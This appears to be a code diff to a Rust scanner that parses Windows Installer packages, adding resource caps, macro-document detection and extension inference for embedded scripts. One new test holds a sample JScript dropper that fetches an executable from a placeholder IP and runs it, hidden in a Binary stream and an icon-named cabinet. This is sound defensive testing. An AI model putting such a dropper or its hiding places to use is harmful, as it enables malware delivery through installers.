@@ -11,6 +11,7 @@ use crate::{heur, Finding};
 use std::collections::HashMap;
 use std::io::{Cursor, Read};
 use std::path::PathBuf;
+use std::rc::Rc;
 
 /// A string pool over this many entries, or a table over this many rows, is no real installer's.
 const MAX_STRINGS: usize = 1_000_000;
@@ -18,6 +19,16 @@ const MAX_ROWS: usize = 200_000;
 /// Most bytes read from one table stream, and from one embedded file or cabinet.
 const TABLE_CAP: u64 = 32 * 1024 * 1024;
 const STREAM_CAP: u64 = 100 * 1024 * 1024;
+
+/// Longest command line, script and total of both looked at. Windows itself stops at 32 KB for a
+/// command; a package can refer to one long string thousands of times.
+const COMMAND_CAP: usize = 64 * 1024;
+const SCRIPT_CAP: usize = 1024 * 1024;
+const COMMANDS_CAP: usize = 8 * 1024 * 1024;
+
+fn clip(s: &str, max: usize) -> &str {
+    &s[..s.floor_char_boundary(max)]
+}
 
 /// The characters of an encoded stream name, two to a UTF-16 unit.
 const NAME_CHARS: &[u8; 64] = b"0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz._";
@@ -37,18 +48,19 @@ fn decode_name(name: &str) -> String {
     out
 }
 
-/// One value of a table row: numbers are kept as text, which is all the checks need.
-type Row = Vec<String>;
+/// One table row: numbers are kept as text, which is all the checks need. Text is shared with the
+/// string pool, since thousands of rows may name the same long string.
+type Row = Vec<Rc<str>>;
 
 pub struct Msi<'a> {
     file: cfb::CompoundFile<Cursor<&'a [u8]>>,
     /// Decoded name, real path, size.
     streams: Vec<(String, PathBuf, u64)>,
-    strings: Vec<String>,
+    strings: Vec<Rc<str>>,
     /// Bytes per string reference.
     wide: usize,
     /// Table name to its columns' types, in order.
-    columns: HashMap<String, Vec<u16>>,
+    columns: HashMap<Rc<str>, Vec<u16>>,
 }
 
 /// Reads a package. `None` for other OLE2 files, and for a document that carries an installer's
@@ -57,7 +69,12 @@ pub fn open(b: &[u8]) -> Option<Msi<'_>> {
     let file = cfb::CompoundFile::open(Cursor::new(b)).ok()?;
     let streams: Vec<_> = file.walk().filter(|e| e.is_stream()).map(|e| (decode_name(e.name()), e.path().to_path_buf(), e.len())).collect();
     let has = |n: &str| streams.iter().any(|(s, _, _)| s == n);
-    if !has("!_StringPool") || !has("!_StringData") || ["WordDocument", "Workbook", "Book", "PowerPoint Document"].iter().any(|n| has(n)) {
+    // Names in an OLE2 file compare without case. Anything Office would act on, a macro project
+    // included, makes it a document whatever tables lie beside it.
+    let document = file.walk().any(|e| {
+        ["WordDocument", "Workbook", "Book", "PowerPoint Document", "VBA", "_VBA_PROJECT", "_VBA_PROJECT_CUR", "Macros"].iter().any(|n| e.name().eq_ignore_ascii_case(n) || decode_name(e.name()).eq_ignore_ascii_case(n))
+    });
+    if !has("!_StringPool") || !has("!_StringData") || document {
         return None;
     }
     let mut m = Msi { file, streams, strings: Vec::new(), wide: 2, columns: HashMap::new() };
@@ -89,7 +106,7 @@ impl Msi<'_> {
         let pool: Vec<u16> = pool.as_chunks::<2>().0.iter().map(|c| u16::from_le_bytes(*c)).collect();
         // The first pair is the code page; its top bit says references take three bytes.
         self.wide = if pool.get(1)? & 0x8000 != 0 { 3 } else { 2 };
-        self.strings.push(String::new());
+        self.strings.push(Rc::from(""));
         let (mut i, mut at) = (2, 0usize);
         while i + 1 < pool.len() && self.strings.len() < MAX_STRINGS {
             let (mut len, uses) = (pool[i] as usize, pool[i + 1]);
@@ -101,7 +118,7 @@ impl Msi<'_> {
             }
             let end = at.saturating_add(len).min(data.len());
             // UTF-8 or the package's code page; what the checks look for is ASCII either way.
-            self.strings.push(String::from_utf8_lossy(&data[at..end]).into_owned());
+            self.strings.push(Rc::from(String::from_utf8_lossy(&data[at..end])));
             at = end;
         }
         Some(())
@@ -127,11 +144,11 @@ impl Msi<'_> {
                 let cell = &data[start + r * w..start + (r + 1) * w];
                 let v = cell.iter().rev().fold(0u32, |v, &c| v << 8 | u32::from(c));
                 values.push(if text(t) {
-                    self.strings.get(v as usize).cloned().unwrap_or_default()
+                    self.strings.get(v as usize).unwrap_or(&self.strings[0]).clone()
                 } else if w == 2 {
-                    (v as i32 - 0x8000).to_string()
+                    Rc::from((v as i32 - 0x8000).to_string())
                 } else {
-                    (v ^ 0x8000_0000).cast_signed().to_string()
+                    Rc::from((v ^ 0x8000_0000).cast_signed().to_string())
                 });
             }
             start += w * total;
@@ -171,7 +188,7 @@ pub(crate) fn remote_agent_finding(product: &str) -> Finding {
 
 /// What the package runs while installing, as `(script extension, text)`.
 fn commands(m: &mut Msi<'_>) -> Vec<(&'static str, String)> {
-    let mut props: HashMap<String, String> = m.table("Property").into_iter().filter(|r| r.len() >= 2).map(|r| (r[0].clone(), r[1].clone())).collect();
+    let mut props: HashMap<Rc<str>, Rc<str>> = m.table("Property").into_iter().filter(|r| r.len() >= 2).map(|r| (r[0].clone(), r[1].clone())).collect();
     let actions = m.table("CustomAction");
     let kind = |r: &Row| r.get(1).and_then(|t| t.parse::<i32>().ok()).unwrap_or(0) & 0x3f;
     // Type 51 sets a property that a later action uses as its command.
@@ -182,26 +199,35 @@ fn commands(m: &mut Msi<'_>) -> Vec<(&'static str, String)> {
         let mut out = String::new();
         let mut rest = s;
         while let Some((before, after)) = rest.split_once('[') {
-            out.push_str(before);
+            out.push_str(clip(before, COMMAND_CAP));
             let (name, tail) = after.split_once(']').unwrap_or((after, ""));
-            out.push_str(props.get(name).map(String::as_str).unwrap_or(name));
+            out.push_str(clip(props.get(name).map_or(name, |v| v), COMMAND_CAP));
             rest = tail;
+            if out.len() >= COMMAND_CAP {
+                break;
+            }
         }
-        out + rest
+        out.push_str(clip(rest, COMMAND_CAP));
+        clip(&out, COMMAND_CAP).to_string()
     };
-    let mut out = Vec::new();
+    let mut out: Vec<(&'static str, String)> = Vec::new();
+    let mut total = 0;
     for r in actions.iter().filter(|r| r.len() >= 4).take(4096) {
         let (source, target) = (&r[2], &r[3]);
-        let value = || props.get(source).cloned().unwrap_or_default();
+        let value = || props.get(source).map(|v| clip(v, SCRIPT_CAP).to_string()).unwrap_or_default();
         match kind(r) {
             2 | 18 | 34 | 50 => out.push(("bat", fill(&format!("{} {target}", if kind(r) == 50 { value() } else { String::new() })))),
-            37 => out.push(("js", target.clone())),
-            38 => out.push(("vbs", target.clone())),
+            37 => out.push(("js", clip(target, SCRIPT_CAP).to_string())),
+            38 => out.push(("vbs", clip(target, SCRIPT_CAP).to_string())),
             53 => out.push(("js", value())),
             54 => out.push(("vbs", value())),
             // The command itself, set for a library action (WiX's quiet execution) to run.
             51 => out.push(("bat", fill(target))),
             _ => {}
+        }
+        total += out.last().map_or(0, |(_, t)| t.len());
+        if total >= COMMANDS_CAP {
+            break;
         }
     }
     out
@@ -228,7 +254,7 @@ pub fn shape(b: &[u8]) -> Option<Shape> {
     for r in m.table("CustomAction") {
         *s.actions.entry(r.get(1).and_then(|t| t.parse::<i32>().ok()).unwrap_or(0) & 0x3f).or_default() += 1;
     }
-    s.remote_agent = m.table("Property").iter().any(|r| r.len() >= 2 && r[0] == "ProductName" && remote_agent(&r[1]));
+    s.remote_agent = m.table("Property").iter().any(|r| r.len() >= 2 && &*r[0] == "ProductName" && remote_agent(&r[1]));
     s.commands = commands(&mut m).into_iter().map(|(_, c)| c).collect::<Vec<_>>().join("\n");
     each_carried(&mut m, |c| {
         match c {
@@ -259,7 +285,7 @@ pub fn table_findings(m: &mut Msi<'_>) -> Vec<Finding> {
             }
         }
     }
-    let product = m.table("Property").into_iter().find(|r| r.first().is_some_and(|p| p == "ProductName")).and_then(|r| r.into_iter().nth(1));
+    let product = m.table("Property").into_iter().find(|r| r.first().is_some_and(|p| &**p == "ProductName")).and_then(|r| r.into_iter().nth(1));
     if let Some(p) = product.filter(|p| remote_agent(p)) {
         out.push(remote_agent_finding(&p));
     }
@@ -268,25 +294,48 @@ pub fn table_findings(m: &mut Msi<'_>) -> Vec<Finding> {
 }
 
 /// A file carried by the package.
-pub enum Carried {
+pub enum Carried<'a> {
     /// A cabinet of installed files, with the names they get once installed (by name in the cabinet).
-    Cabinet(Vec<u8>, HashMap<String, String>),
+    Cabinet(Vec<u8>, &'a HashMap<String, String>),
     /// A program or script the installation itself uses.
     Helper(String, Vec<u8>),
 }
 
 /// Calls `each` with every cabinet and helper, one in memory at a time. False stops.
-pub fn each_carried(m: &mut Msi<'_>, mut each: impl FnMut(Carried) -> bool) {
+pub fn each_carried(m: &mut Msi<'_>, mut each: impl FnMut(Carried<'_>) -> bool) {
     // File table: key, component, "SHORT~1.EXE|long name.exe". Cabinets name files by the key.
-    let names: HashMap<String, String> = m.table("File").into_iter().filter(|r| r.len() >= 3).map(|r| (r[0].clone(), r[2].rsplit('|').next().unwrap_or(&r[2]).to_string())).collect();
+    let mut names: HashMap<String, String> =
+        m.table("File").into_iter().filter(|r| r.len() >= 3 && r[0].len() + r[2].len() <= 1024).map(|r| (r[0].to_string(), r[2].rsplit('|').next().unwrap_or(&r[2]).to_string())).collect();
+    // Scripts run from the Binary table or as an installed file carry no extension of their own:
+    // the action's type says what they are, and every script check goes by it.
+    let mut scripts: HashMap<Rc<str>, &str> = HashMap::new();
+    for r in m.table("CustomAction").iter().filter(|r| r.len() >= 4) {
+        let kind = r[1].parse::<i32>().unwrap_or(0) & 0x3f;
+        if let 5 | 6 | 21 | 22 = kind {
+            scripts.insert(r[2].clone(), if kind % 16 == 5 { "js" } else { "vbs" });
+        }
+    }
+    let named = |name: &str, ext: Option<&&str>| match ext {
+        Some(e) if !name.to_ascii_lowercase().ends_with(&format!(".{e}")) => format!("{name}.{e}"),
+        _ => name.to_string(),
+    };
+    for (key, name) in names.iter_mut() {
+        *name = named(name, scripts.get(key.as_str()));
+    }
     let streams: Vec<_> = m.streams.iter().filter(|(n, _, len)| !n.starts_with('!') && *len > 0 && *len <= STREAM_CAP).cloned().collect();
     for (name, path, _) in streams.into_iter().take(2_000) {
-        // Icons and the summary are neither.
-        if name.starts_with("Icon.") || name.starts_with('\u{5}') {
-            continue;
+        if name.starts_with('\u{5}') {
+            continue; // the summary
         }
         let Some(data) = m.read(&path, STREAM_CAP) else { continue };
-        let item = if crate::cabinet::is_cab(&data) { Carried::Cabinet(data, names.clone()) } else { Carried::Helper(name.strip_prefix("Binary.").unwrap_or(&name).to_string(), data) };
+        let item = if crate::cabinet::is_cab(&data) {
+            Carried::Cabinet(data, &names)
+        } else if name.starts_with("Icon.") {
+            continue; // by its name alone this could be the cabinet
+        } else {
+            let key = name.strip_prefix("Binary.").unwrap_or(&name);
+            Carried::Helper(named(key, scripts.get(key)), data)
+        };
         if !each(item) {
             return;
         }
@@ -379,6 +428,32 @@ pub(crate) mod tests {
         c.into_inner().into_inner()
     }
 
+    fn text(rows: Vec<Row>) -> Vec<Vec<String>> {
+        rows.into_iter().map(|r| r.iter().map(|c| c.to_string()).collect()).collect()
+    }
+
+    #[test]
+    fn one_long_string_named_by_every_row_costs_its_size_once() {
+        // 60,000 rows of the same 60 KB value: 3.6 GB if each row had its own copy.
+        let long = "a".repeat(60_000);
+        let props = vec![("Name", long.as_str()); 60_000];
+        let actions = vec![(34, "x", "[Name][Name][Name][Name]"); 3_000];
+        let t = std::time::Instant::now();
+        assert!(found(&build(&props, &actions, &[], &[])).is_empty());
+        assert!(t.elapsed().as_secs() < 20, "{:?}", t.elapsed());
+    }
+
+    #[test]
+    fn nothing_hides_behind_a_name() {
+        let dropper = br#"var x=new ActiveXObject("MSXML2.XMLHTTP");x.open("GET","http://203.0.113.9/a.exe");WScript.CreateObject("WScript.Shell").Run("a.exe");"#;
+        // A script in the Binary table under a plain key, and a cabinet named like an icon.
+        assert_eq!(found(&build(&[], &[(5, "abc", "")], &[], &[("Binary.abc", dropper)])), ["builtin.script_download_run@msi"]);
+        let cab = crate::cabinet::tests::build(&[("f1", dropper)], cab::CompressionType::MsZip);
+        assert_eq!(found(&build(&[], &[], &[("f1", "a.js")], &[("Icon.data", &cab)])), ["builtin.script_download_run@msi"]);
+        // A workbook with an installer's tables beside it is a workbook, in any spelling.
+        assert!(open(&build(&[], &[], &[], &[("WORKBOOK", b"x")])).is_none());
+    }
+
     fn found(b: &[u8]) -> Vec<String> {
         crate::scan_named("a.msi", b, None, None).findings.into_iter().map(|f| f.rule).collect()
     }
@@ -387,8 +462,8 @@ pub(crate) mod tests {
     fn tables_come_back_as_written() {
         let b = build(&[("ProductName", "Phan mem A"), ("Manufacturer", "B")], &[(34, "TARGETDIR", "notepad.exe a.txt")], &[("fil1", "SETUP~1.EXE|Setup file.exe")], &[]);
         let mut m = open(&b).unwrap();
-        assert_eq!(m.table("Property"), [["ProductName", "Phan mem A"], ["Manufacturer", "B"]]);
-        assert_eq!(m.table("CustomAction"), [["Action0", "34", "TARGETDIR", "notepad.exe a.txt"]]);
+        assert_eq!(text(m.table("Property")), [["ProductName", "Phan mem A"], ["Manufacturer", "B"]]);
+        assert_eq!(text(m.table("CustomAction")), [["Action0", "34", "TARGETDIR", "notepad.exe a.txt"]]);
         assert_eq!(found(&b), Vec::<String>::new());
         // A Word file that also has the tables is Word's to open.
         let doc = build(&[], &[], &[], &[("WordDocument", b"x")]);
@@ -420,8 +495,8 @@ pub(crate) mod tests {
         p.write_stream("Binary.helper").unwrap().write_all(b"MZ").unwrap();
         let b = p.into_inner().unwrap().into_inner();
         let mut m = open(&b).unwrap();
-        assert_eq!(m.table("Property"), [["Alpha", &long], ["ProductName", "Phan mem A"]]);
-        assert_eq!(m.table("CustomAction"), [["A", "3106", "", "notepad.exe", "-7"], ["B", "34", "", "cmd.exe", "-7"]]);
+        assert_eq!(text(m.table("Property")), [["Alpha", &long], ["ProductName", "Phan mem A"]]);
+        assert_eq!(text(m.table("CustomAction")), [["A", "3106", "", "notepad.exe", "-7"], ["B", "34", "", "cmd.exe", "-7"]]);
         assert!(m.streams.iter().any(|(n, _, _)| n == "Binary.helper"));
     }
 
